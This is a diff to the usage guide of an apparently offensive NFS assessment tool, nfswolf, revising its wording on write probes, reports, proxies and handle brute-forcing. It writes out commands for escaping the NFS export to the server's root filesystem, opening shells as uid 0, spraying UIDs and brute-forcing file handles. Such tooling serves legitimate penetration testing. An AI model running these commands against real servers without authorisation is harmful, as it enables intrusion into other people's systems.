@@ -23,7 +23,7 @@ Probes every host on the /24 for portmapper (111/tcp) and NFS (2049/tcp). Report
 nfswolf analyze 10.0.0.5 --json --quiet > audit.json
 ```
 
-Checks the target for the 43 findings `analyze` detects. The `--json` flag captures machine-readable results; `--quiet` suppresses status lines so only the JSON hits stdout.
+Checks the target for the 43 findings `analyze` detects; three of them (F-1.2, F-4.1, F-7.5) are tested only with `--allow-write`. The `--json` flag captures machine-readable results; `--quiet` suppresses status lines so only the JSON hits stdout.
 
 ### Step 3: Escape the export boundary
 
@@ -47,7 +47,7 @@ Opens an interactive shell rooted at the escaped filesystem handle. With `--uid 
 nfswolf convert -i audit.json --format html -o report.html --title "ACME Corp NFS Assessment"
 ```
 
-Renders the analysis results into a self-contained HTML report with severity charts, finding details, and remediation guidance.
+Renders the analysis results into a self-contained HTML report with a findings table per host: severity, finding details, evidence, and remediation guidance.
 
 ---
 
@@ -83,7 +83,7 @@ When you need a fast answer about a single server:
 nfswolf analyze 10.0.0.5
 ```
 
-This runs every check and prints findings to the terminal with ANSI-colored severity ratings. No flags needed; the defaults cover the standard assessment surface. Total runtime is typically 5-15 seconds.
+This runs every read-only check and prints findings to the terminal with ANSI-colored severity ratings. No flags needed for a read-only audit; add `--allow-write` to include the squash probes (F-1.2, F-4.1, F-7.5), which create and remove a test file. Total runtime is typically 5-15 seconds.
 
 For a slightly richer view that also tests export escape:
 
@@ -127,7 +127,7 @@ The escape output includes a ready-to-paste `nfswolf shell --handle` command:
 
 ```
   Results:
-    [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3 v4]  no_root_squash,rw
+    [OS-ESCAPE]  inode 2 gen=0 (ext2/3/4, JFS)  via MOUNT v3 /srv/nfs   [v3 v4]  uid=1000  no_root_squash,rw
          handle: 01000700020000020000000002000000...
          ext4 inode 2 gen-based handle; ...
          rootfs dirs: bin, boot, dev, etc, proc, sys, usr, var (score: 70)
@@ -135,8 +135,8 @@ The escape output includes a ready-to-paste `nfswolf shell --handle` command:
   1 handle(s) found from 3 seeds. 1 confirmed server rootfs.
 
   Next steps: Copy the handle above and use it with:
-    nfswolf shell 10.0.0.5 --handle 01000700020000020000000002000000...
-    nfswolf mount 10.0.0.5 /mnt/escape --handle 01000700020000020000000002000000...
+    nfswolf shell 10.0.0.5 --handle 01000700020000020000000002000000... --uid 1000 --gid 1000
+    nfswolf mount 10.0.0.5 --handle 01000700020000020000000002000000... --uid 1000 --gid 1000 /mnt/escape
 ```
 
 ---
@@ -184,7 +184,7 @@ nfswolf escape 10.129.0.5:/srv --proxy 127.0.0.1:1080
 nfswolf shell 10.129.0.5:/srv --proxy 127.0.0.1:1080
 ```
 
-The SOCKS5 proxy is inline, with no external crate dependency. It handles DNS resolution on the proxy side, so target hostnames do not need to resolve locally.
+The SOCKS5 proxy is inline, with no external crate dependency. It sends the proxy an IPv4 address, so target hostnames must resolve locally (or be given as IP addresses), and IPv6 targets cannot go through it.
 
 !!! warning "UDP not supported"
     SOCKS5 only tunnels TCP. The `--scan-udp` flag cannot be combined with `--proxy`. If you need UDP NFS discovery through a tunnel, run nfswolf directly on the pivot host.
@@ -273,7 +273,7 @@ nfswolf shell 10.0.0.5:/srv --uid 0 --aux-gids 0,42,15,33
 # UID spray to find which identities have access
 nfswolf uid-spray 10.0.0.5:/srv --uid-start 0 --uid-end 5000
 
-# Brute-force handles with a known seed
+# Brute-force handles (the seed is derived by mounting the export)
 nfswolf brute-handle 10.0.0.5:/srv --inode-start 2 --inode-end 1000
 ```
 
